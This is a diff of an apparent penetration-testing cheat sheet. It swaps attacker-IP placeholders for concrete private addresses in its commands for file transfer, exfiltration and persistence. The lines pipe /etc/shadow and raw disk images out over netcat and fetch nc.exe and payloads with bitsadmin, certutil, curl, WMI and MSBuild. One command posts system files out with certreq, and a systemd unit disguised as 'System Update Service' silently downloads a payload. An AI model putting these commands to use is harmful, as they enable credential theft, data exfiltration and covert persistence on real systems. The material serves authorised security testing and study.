@@ -34,11 +34,11 @@ where certutil bitsadmin powershell wmic certreq expand esentutl
 ### Network Egress Testing
 ```bash
 # Linux: Test outbound connectivity
-timeout 2 bash -c 'echo > /dev/tcp/<ATTACKER_IP>/80' && echo "Port 80 OPEN"
-curl -I http://<ATTACKER_IP>:8000/
+timeout 2 bash -c 'echo > /dev/tcp/172.16.5.200/80' && echo "Port 80 OPEN"
+curl -I http://172.16.5.200:8000/
 
 # Windows: Test outbound connectivity
-Test-NetConnection -ComputerName <ATTACKER_IP> -Port 80
+Test-NetConnection -ComputerName 172.16.5.200 -Port 80
 ```
 
 ### Capability Enumeration
@@ -116,10 +116,10 @@ openssl version
 
 ```cmd
 :: Method A: Bitsadmin (Reliable, supports resume)
-bitsadmin /transfer wcb /priority foreground http://<ATTACKER_IP>/nc.exe C:\Users\Public\nc.exe
+bitsadmin /transfer wcb /priority foreground http://172.16.5.200/nc.exe C:\Users\Public\nc.exe
 
 :: Method B: Certutil (Bypasses some basic filters, but often AMSI-flagged)
-certutil.exe -urlcache -split -f http://<ATTACKER_IP>/nc.exe C:\Users\Public\nc.exe
+certutil.exe -urlcache -split -f http://172.16.5.200/nc.exe C:\Users\Public\nc.exe
 
 :: Method C: WebDAV/SMB Utilities (If port 445/80 is open to attacker WebDAV)
 expand.exe \\webdav\folder\file.cab C:\ADS\file.cab
@@ -133,7 +133,7 @@ xcopy \\webdavserver\webdav\nc.exe C:\ADS\nc.exe
 :: Method A: CertReq (HTTP POST upload - highly effective for egress)
 :: Attacker: nc -lvnp 8000
 :: Target:
-certreq.exe -Post -config http://<ATTACKER_IP>:8000/ C:\Windows\win.ini
+certreq.exe -Post -config http://172.16.5.200:8000/ C:\Windows\win.ini
 
 :: Method B: Makecab (Compress and move via UNC)
 makecab \\webdavserver\webdav\nc.exe \\webdavserver\webdav\nc.cab
@@ -152,16 +152,16 @@ makecab \\webdavserver\webdav\nc.exe \\webdavserver\webdav\nc.cab
 # Method A: OpenSSL (Encrypted, bypasses HTTP inspection)
 # Attacker: openssl s_server -quiet -accept 80 -cert cert.pem -key key.pem < LinEnum.sh
 # Target:
-openssl s_client -connect <ATTACKER_IP>:80 -quiet > LinEnum.sh
+openssl s_client -connect 172.16.5.200:80 -quiet > LinEnum.sh
 
 # Method B: Curl / Wget (If available)
-curl -k -o /tmp/payload.sh https://<ATTACKER_IP>/payload.sh
-wget --no-check-certificate http://<ATTACKER_IP>:8000/payload.sh
+curl -k -o /tmp/payload.sh https://172.16.5.200/payload.sh
+wget --no-check-certificate http://172.16.5.200:8000/payload.sh
 
 # Method C: Tar + Netcat (Stream transfer, no disk write of archive)
 # Attacker: tar czf - /path/to/exfil | nc -l -p 8000
 # Target:
-nc <ATTACKER_IP> 8000 | tar xzf - -C /tmp/
+nc 172.16.5.200 8000 | tar xzf - -C /tmp/
 ```
 
 ### UPLOAD (Data Exfiltration)
@@ -169,13 +169,13 @@ nc <ATTACKER_IP> 8000 | tar xzf - -C /tmp/
 ```bash
 # Method A: Base64 + Netcat (Bypasses binary file inspection)
 # Target:
-base64 /etc/shadow | nc <ATTACKER_IP> 8000
+base64 /etc/shadow | nc 172.16.5.200 8000
 # Attacker:
 nc -l -p 8000 | base64 -d > shadow_copy
 
 # Method B: DD (Raw disk/partition exfiltration)
 # Target:
-dd if=/dev/sda1 | nc <ATTACKER_IP> 8000
+dd if=/dev/sda1 | nc 172.16.5.200 8000
 # Attacker:
 nc -l -p 8000 | dd of=/tmp/disk.img
 ```
@@ -206,13 +206,13 @@ expand legitimate_file.txt:nc.exe nc_recovered.exe
 ```powershell
 # WMI Download
 $wmi = [WMIClass]"Win32_Process"
-$wmi.Create("powershell.exe -c `"(New-Object Net.WebClient).DownloadFile('http://<IP>/nc.exe','C:\temp\nc.exe')`"")
+$wmi.Create("powershell.exe -c `"(New-Object Net.WebClient).DownloadFile('http://172.16.5.25/nc.exe','C:\temp\nc.exe')`"")
 ```
 ```xml
 <!-- MSBuild Download (Save as build.xml) -->
 <Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
   <Target Name="Download">
-    <Exec Command="powershell.exe -c (New-Object Net.WebClient).DownloadFile('http://<IP>/nc.exe','C:\temp\nc.exe')" />
+    <Exec Command="powershell.exe -c (New-Object Net.WebClient).DownloadFile('http://172.16.5.25/nc.exe','C:\temp\nc.exe')" />
   </Target>
 </Project>
 ```
@@ -228,7 +228,7 @@ cat > /tmp/.update.service << 'EOF'
 Description=System Update Service
 [Service]
 Type=oneshot
-ExecStart=/bin/bash -c 'curl -s -o /tmp/.payload http://<ATTACKER_IP>/payload'
+ExecStart=/bin/bash -c 'curl -s -o /tmp/.payload http://172.16.5.200/payload'
 [Install]
 WantedBy=multi-user.target
 EOF
